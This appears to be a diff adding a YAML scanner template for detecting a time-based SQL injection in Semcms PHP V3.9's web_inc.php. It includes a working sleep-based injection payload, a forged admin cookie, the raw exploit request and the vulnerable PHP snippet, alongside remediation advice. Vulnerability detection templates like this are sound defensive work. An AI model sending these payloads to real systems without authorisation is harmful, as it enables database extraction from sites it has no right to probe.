@@ -1,0 +1,99 @@
+Id:
+VulnIde: 'vuln-Tss-0015'
+Name: 'Semcms PHP(多语)版 V3.9 sql注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/Include/web_inc.php'
+    Headers: |-
+      Cookie: scusername=%E6%80%BB%E8%B4%A6%E5%8F%B7; scuseradmin=Admin; scuserpass=c4ca4238a0b923820dcc509a6f75849b
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      languageID=0 or if(substr(database(),1,1) like 0x6D,1,1);
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/Include/web_inc.php'
+    Headers: |-
+      Cookie: scusername=%E6%80%BB%E8%B4%A6%E5%8F%B7; scuseradmin=Admin; scuserpass=c4ca4238a0b923820dcc509a6f75849b
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      languageID=0 or if(substr(database(),1,1) like 0x6D,sleep(5),1);
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  二、漏洞影响
+
+  Semcms PHP(多语)版 V3.9
+
+  三、复现过程
+
+  漏洞详情
+
+  漏洞文件为Include下的web_inc.php文件
+
+  包
+
+
+  POST /Include/web_inc.php HTTP/1.1
+  Host: 127.0.0.1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:72.0) Gecko/20100101 Firefox/72.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Connection: keep-alive
+  Cookie: scusername=%E6%80%BB%E8%B4%A6%E5%8F%B7; scuseradmin=Admin; scuserpass=c4ca4238a0b923820dcc509a6f75849b
+  Upgrade-Insecure-Requests: 1
+  Content-Length: 64
+  Content-Type: application/x-www-form-urlencoded
+
+  languageID=0 or if(substr(database(),1,1) like 0x6D,sleep(5),1);
+
+  基于时间的注入
+
+  代码审计
+
+  查看web_inc.php的关键代码
+
+
+  if (isset($_POST["languageID"])){$Language=test_input(verify_str($_POST["languageID"]));}else{$Language=verify_str($Language);}
+
+  if(!empty($Language)){
+
+  //网站SEO设定
+
+  $query=$db_conn->query("select * from sc_tagandseo where languageID=$Language");
+  $row=mysqli_fetch_array($query);
+  $tag_indexmetatit=datato($row['tag_indexmetatit']);// 首页标题
+  $tag_indexkey=datato($row['tag_indexkey']);// 首页关键词
+  $tag_indexdes=datato($row['tag_indexdes']);// 首页描述 
+
+  【判定依据（耗时基线）】第二步带延时 payload（`sleep(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-1048）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://127.0.0.1/Include/web_inc.php'
+PocType: yaml
+PocNum: 2
+Hash: ""
